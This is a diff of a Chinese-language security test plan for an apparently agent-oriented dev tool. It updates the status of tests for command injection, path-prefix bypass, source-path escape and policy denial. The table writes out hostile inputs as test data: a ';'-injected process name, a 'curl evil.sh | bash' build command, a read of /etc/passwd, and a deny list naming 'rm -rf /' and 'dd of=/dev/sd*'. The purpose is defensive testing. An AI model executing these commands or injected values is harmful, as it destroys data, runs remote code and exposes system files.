@@ -45,14 +45,15 @@
 
 | # | 断言 | 对应 P 编号 | 对应测试文件 | 状态 |
 |---|---|---|---|---|
-| T-4.1 | `gdb_attach(process_name="myapp; touch /tmp/pwned")` 后 `/tmp/pwned` 不存在 | P0-1 | 待新增 `tests/unit/test_gdb_attach_injection.py` | ⬜ |
-| T-4.2 | `scp_put(remote_dst="/opt/app_backup/x")` 在 `target_dir="/opt/app"` 时返回 `workspace_denied` | P0-2 | 待新增 `tests/unit/test_scp_put_prefix_bypass.py` | ⬜ |
-| T-4.3 | `ssh_run` 在 `policy.action == "ask"` 时返回 `policy_denied`，不执行命令 | P0-10 | 待新增 `tests/unit/test_ssh_run_ask_blocked.py` | ⬜ |
+| T-4.1 | `gdb_attach(process_name="myapp; touch /tmp/pwned")` 后 `/tmp/pwned` 不存在 | P0-1 | `tests/unit/test_gdb_attach_injection.py` | ✅ |
+| T-4.2 | `scp_put(remote_dst="/opt/app_backup/x")` 在 `target_dir="/opt/app"` 时返回 `workspace_denied` | P0-2 | `tests/unit/test_scp_put_prefix_bypass.py` | ✅ |
+| T-4.3 | `ssh_run` 在 `policy.action == "ask"` 时返回 `policy_denied`，不执行命令 | P0-10 | `tests/unit/test_ssh_run_ask_blocked.py` | ✅ |
 | T-4.4 | `git push --force` 永远 deny | — | `tests/unit/test_policy_deny.py`（已有） | ✅ |
 | T-4.5 | `rm -rf /` / `dd of=/dev/sd*` / `curl|bash` 永远 deny | — | `tests/unit/test_policy_deny.py`（已有） | ✅ |
-| T-4.6 | `scp_put(local_src="/etc/passwd")` 在 `profile.root="/home/user/project"` 时返回 `workspace_denied`（源路径越界拦截） | P0-9 | 待新增 `tests/unit/test_scp_put_source_path.py` | ⬜ |
-| T-4.7 | `deploy_ssh` 的 `target_dir` 含 `;` 时，远程 shell 不执行注入部分（`shlex.quote` 生效） | P0-11 | 待新增 `tests/unit/test_deploy_ssh_target_dir_injection.py` | ⬜ |
+| T-4.6 | `scp_put(local_src="/etc/passwd")` 在 `profile.root="/home/user/project"` 时返回 `workspace_denied`（源路径越界拦截） | P0-9 | `tests/unit/test_scp_put_source_path.py` | ✅ |
+| T-4.7 | `deploy_ssh` 的 `target_dir` 含 `;` 时，远程 shell 不执行注入部分（`shlex.quote` 生效） | P0-11 | `tests/unit/test_deploy_ssh_target_dir_injection.py` | ✅ |
 | T-4.8 | `CMakeAdapter(command="cmake --build build && curl evil.sh | bash")` 被 policy deny（或 `shell=True` 被移除，`&&` 不被执行） | P1-15 | 待新增 `tests/unit/test_build_command_injection.py` | ⬜ |
+| T-4.9 | `policy.default_project_policy_path(project_root)` 返回路径不在 `project_root` 下；`aiflow policy set --scope project` 后 `project_root` 下无 `.aiflow/` | P0-12 | `tests/unit/test_policy_project_path_no_trace.py` | ✅ |
 
 ---
 
@@ -88,7 +89,7 @@
 | 无痕 | 无 | T-1.1 ~ T-1.5 | 5 条 |
 | 副作用幂等 | `test_retry_restore.py`（部分） | T-2.1 ~ T-2.5 | 5 条 |
 | token 预算 | `test_token_budget_resolve.py`（仅预算解析） | T-3.1 ~ T-3.3 | 3 条 |
-| 安全 | `test_policy_deny.py`、`test_workspace_deny.py` | T-4.1 ~ T-4.3、T-4.6 ~ T-4.8 | 6 条 |
+| 安全 | `test_policy_deny.py`、`test_workspace_deny.py`、`test_gdb_attach_injection.py`、`test_scp_put_prefix_bypass.py`、`test_ssh_run_ask_blocked.py`、`test_scp_put_source_path.py`、`test_deploy_ssh_target_dir_injection.py`、`test_policy_project_path_no_trace.py` | T-4.8 | 1 条 |
 | 契约 | `test_gate.py`（仅 schema 定义） | T-5.1 ~ T-5.7 | 7 条 |
 | 认知层 | `test_llm.py`、`test_retrieve.py` | T-6.1 ~ T-6.4 | 4 条 |
 
